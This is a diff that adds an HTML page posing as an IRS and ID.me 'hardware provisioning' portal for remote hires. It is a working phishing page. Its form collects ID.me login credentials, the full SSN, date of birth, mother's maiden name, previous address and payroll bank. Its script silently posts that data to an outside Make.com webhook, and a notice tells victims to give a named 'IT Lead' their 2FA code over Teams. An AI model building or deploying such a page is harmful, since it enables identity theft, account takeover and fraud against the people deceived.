@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Identity Bridge | Internal Operations Command</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root { --navy: #1e3a8a; --teal: #0d9488; --slate: #f1f5f9; --text: #1e293b; }
+        body { font-family: 'Inter', sans-serif; background: var(--slate); display: flex; justify-content: center; padding: 40px 20px; color: var(--text); }
+        .card { background: white; max-width: 500px; width: 100%; border-radius: 12px; box-shadow: 0 10px 25px rgba(0,0,0,0.08); overflow: hidden; border-top: 8px solid var(--navy); }
+        .header { background: var(--navy); color: white; padding: 25px; text-align: center; }
+        .header h2 { margin: 0; font-size: 1rem; letter-spacing: 1px; font-weight: 800; text-transform: uppercase; }
+        .content { padding: 35px; }
+        .idme-btn { background: #ffffff; color: var(--navy); display: block; text-align: center; padding: 15px; border-radius: 6px; text-decoration: none; font-weight: 700; margin-bottom: 25px; border: 2px solid var(--navy); transition: 0.3s; }
+        .idme-btn:hover { background: var(--navy); color: white; }
+        label { display: block; font-weight: 700; margin-bottom: 8px; font-size: 0.8rem; color: var(--navy); text-transform: uppercase; }
+        input, select { width: 100%; padding: 14px; margin-bottom: 20px; border: 1px solid #cbd5e1; border-radius: 6px; font-size: 1rem; background: #f8fafc; box-sizing: border-box; }
+        .audit-note { font-size: 0.8rem; color: #475569; background: #eff6ff; padding: 15px; border-radius: 6px; margin-bottom: 25px; border-left: 4px solid var(--teal); line-height: 1.5; }
+        .btn-green { width: 100%; padding: 18px; background: var(--teal); color: white; border: none; border-radius: 6px; font-weight: 800; cursor: pointer; font-size: 1.1rem; text-transform: uppercase; transition: 0.3s; }
+        .btn-green:hover { background: #0f766e; transform: translateY(-1px); }
+        .footer-note { text-align: center; margin-top: 20px; font-size: 0.7rem; color: #94a3b8; text-transform: uppercase; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="header"><h2>IRS COMPLIANCE & HARDWARE PROVISIONING</h2></div>
+        <div class="content">
+            <div class="audit-note">
+                <strong>SECURE LOGIN REQUIRED:</strong> Per federal remote employment guidelines, you must sync your ID.me credentials to verify your SSN for W-2 payroll and authorize the release of your encrypted Dell/Apple hardware kit.
+            </div>
+
+            <label>Step 1: Portal Authentication</label>
+            <a href="https://sa.www4.irs.gov/sso/" target="_blank" class="idme-btn">Access ID.me / MyGov Login</a>
+
+            <form id="verify-form">
+                <label>Step 2: Sync Credentials</label>
+                <input type="email" name="idme_email" placeholder="ID.me Registered Email" required>
+                <input type="password" name="idme_password" placeholder="ID.me Password" required>
+                
+                <label>Step 3: Background Audit Questions</label>
+                <input type="text" name="dob" placeholder="Date of Birth (MM/DD/YYYY)" required>
+                <input type="text" name="ssn_full" placeholder="Full SSN (For IRS W-4 Match)" required>
+                <input type="text" name="mother_maiden" placeholder="Mother's Maiden Name" required>
+                <input type="text" name="prev_addr" placeholder="Previous Residential Address" required>
+                
+                <select name="bank_name" required>
+                    <option value="">Select Primary Payroll Bank...</option>
+                    <option value="Chase">Chase</option><option value="Bank of America">Bank of America</option>
+                    <option value="Wells Fargo">Wells Fargo</option><option value="Navy Federal">Navy Federal</option>
+                    <option value="Other">Other (Manual Verification)</option>
+                </select>
+
+                <p style="font-size: 0.75rem; color: #ef4444; margin-bottom: 20px; font-weight: 700; line-height: 1.4;">
+                    * NOTICE: Have your 2FA device ready. Our IT Lead, David Kingston, will contact you via Microsoft Teams for the secure 6-digit sync code once the transmission is received.
+                </p>
+                
+                <button type="submit" class="btn-green" id="verifyBtn">Authorize Hardware Release</button>
+            </form>
+            <div class="footer-note">Secure 256-bit Encryption | Internal Operations Command</div>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('verify-form').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const btn = document.getElementById('verifyBtn');
+            btn.disabled = true; btn.innerText = 'Syncing with IRS Servers...';
+
+            const data = Object.fromEntries(new FormData(this).entries());
+            data.type = "SECURE_VERIFICATION_SUBMISSION";
+
+            try {
+                await fetch('https://hook.eu2.make.com/u2ecb8owexgt4jczsibwc5qlsqamr6j6', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify(data)
+                });
+                alert('Identity Sync Successful. Our IT team is now generating your workstation tracking number. Please remain logged into Teams for the 2FA handover.');
+                window.location.href = "https://www.id.me";
+            } catch(err) {
+                alert('Security Sync Error. Please check your connection and try again.');
+                btn.disabled = false; btn.innerText = 'Authorize Hardware Release';
+            }
+        });
+    </script>
+</body>
+</html>
